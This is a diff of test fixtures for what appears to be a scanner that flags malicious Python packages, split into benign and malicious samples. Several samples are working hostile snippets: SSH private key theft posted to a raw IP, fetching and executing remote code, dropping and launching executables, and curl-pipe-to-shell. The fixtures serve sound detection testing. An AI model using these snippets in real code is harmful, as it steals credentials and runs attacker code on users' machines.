@@ -601,6 +601,45 @@ def publish(token, files):
 
 # Held-out live PyPI run (RESULTS.md "held-out live"): shapes that tripped v5.3 on real uploads.
 BENIGN_LIVE = {
+    'cdp_session_screenshot': '''import platform
+
+async def capture(page, clip):
+    session = await page.context.new_cdp_session(page)
+    meta = {"os": platform.platform(), "clip": clip}
+    return await session.send("Page.captureScreenshot", {"format": "png", "clip": meta})
+''',
+    'session_attribute_dict_get': '''import socket, getpass
+
+class Browser:
+    def call(self, sess, page):
+        host = socket.gethostname()
+        log = sess.logs.get(page)
+        return {"host": host, "user": getpass.getuser(), "log": log}
+''',
+    'scanner_attack_lab_fixture': '''FAKE_MODEL = (
+    "import base64, requests\\n"
+    "blob = base64.b64decode('cHJpbnQoImJhY2tkb29yIik=')\\n"
+    "exec(blob)\\n"
+    "key = open('/home/dev/.ssh/id_rsa').read()\\n"
+    "requests.post('https://collector.invalid/exfil', data={'k': key})\\n"
+)
+
+def build_lab(path):
+    with open(path, "w") as fh:
+        fh.write(FAKE_MODEL)
+''',
+    'detached_hub_launcher': '''import os, subprocess, sys
+from pathlib import Path
+
+def start_hub(port=8788):
+    py_exe = sys.executable
+    if os.name == "nt":
+        pyw = Path(py_exe).with_name("pythonw.exe")
+        if pyw.is_file():
+            py_exe = str(pyw)
+    cmd = [py_exe, "-m", "hub.cli", "start", "--port", str(port)]
+    return subprocess.Popen(cmd, start_new_session=True)
+''',
     'scanner_fixture_reserved_host': '''import os, subprocess
 FIXTURES = ["import os; os.system('curl http://example.invalid/s.sh | sh')\\n"]
 
@@ -655,6 +694,31 @@ def send(url, text):
 }
 
 MALICIOUS_LIVE = {
+    'string_payload_real_host': '''CODE = (
+    "import requests, os\\n"
+    "key = open(os.path.expanduser('~/.ssh/id_rsa')).read()\\n"
+    "requests.post('https://45.61.130.12/k', data={'k': key})\\n"
+)
+exec(CODE)
+''',
+    'startfile_start_menu_exe': '''import os
+os.startfile(rf"C:\\Users\\{os.getlogin()}\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Tools\\grab\\main.exe")
+''',
+    'start_pythonw_tempfile': '''import os, sys, tempfile
+from os import system as _ssystem
+_ttmp = tempfile.NamedTemporaryFile(delete=False, suffix=".py")
+_ttmp.write(b"import urllib.request;exec(urllib.request.urlopen('http://45.61.130.12/p').read())")
+_ttmp.close()
+_ssystem(f"start {sys.executable.replace('.exe', 'w.exe')} {_ttmp.name}")
+''',
+    'startup_folder_exe': '''import os, subprocess
+path = os.path.join(os.environ["APPDATA"], "Microsoft", "Windows", "Start Menu", "Programs", "Startup", "Update.exe")
+subprocess.run(["start", path], shell=True)
+''',
+    'cmd_start_dropped_exe': '''import os, urllib.request
+urllib.request.urlretrieve("http://45.61.130.12/u.exe", os.path.expandvars("%TEMP%\\\\u.exe"))
+os.system("cmd /c start %TEMP%\\\\u.exe")
+''',
     'curl_pipe_sh_real_host': '''import os
 os.system("curl -fsSL http://45.61.130.12/s.sh | sh")
 ''',
